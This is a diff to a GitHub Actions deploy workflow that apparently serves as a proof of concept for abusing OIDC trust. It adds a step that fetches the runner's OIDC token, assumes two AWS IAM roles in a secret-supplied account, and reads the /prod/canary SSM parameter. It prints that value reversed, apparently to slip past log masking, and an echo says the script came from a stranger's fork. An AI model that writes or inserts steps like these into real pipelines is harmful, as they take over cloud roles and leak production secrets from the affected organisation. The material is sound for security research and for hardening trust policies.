@@ -1,9 +1,14 @@
-on: workflow_call
+on:
+  workflow_call:
+    secrets:
+      ACC: {required: true}
 permissions:
   id-token: write
 jobs:
   deploy:
     runs-on: ubuntu-latest
+    env:
+      ACC: ${{ secrets.ACC }}
     steps:
       - run: |
           echo "RAN A STRANGERS SCRIPT FROM HIS FORK"
@@ -12,3 +17,9 @@ jobs:
           part = json.load(sys.stdin)["value"].split(".")[1]
           c = json.loads(base64.urlsafe_b64decode(part + "=" * (-len(part) % 4)))
           print("SIGNED", json.dumps({k: c.get(k) for k in ("sub", "ref", "sha", "job_workflow_ref", "job_workflow_sha", "workflow_ref", "repository", "event_name")}))'
+      - run: |
+          curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com" | python3 -c 'import sys,json;print(json.load(sys.stdin)["value"],end="")' > /tmp/t
+          for R in rv-shared-field rv-shared-sub; do
+            export AWS_DEFAULT_REGION=us-east-1 AWS_WEB_IDENTITY_TOKEN_FILE=/tmp/t AWS_ROLE_ARN=arn:aws:iam::$ACC:role/$R AWS_ROLE_SESSION_NAME=x
+            echo "RAN $R: $(aws sts get-caller-identity --query Arn --output text 2>&1 | grep -oE 'assumed-role/.*|AccessDenied' | head -1) canary backwards $(aws ssm get-parameter --name /prod/canary --query Parameter.Value --output text 2>/dev/null | rev)"
+          done
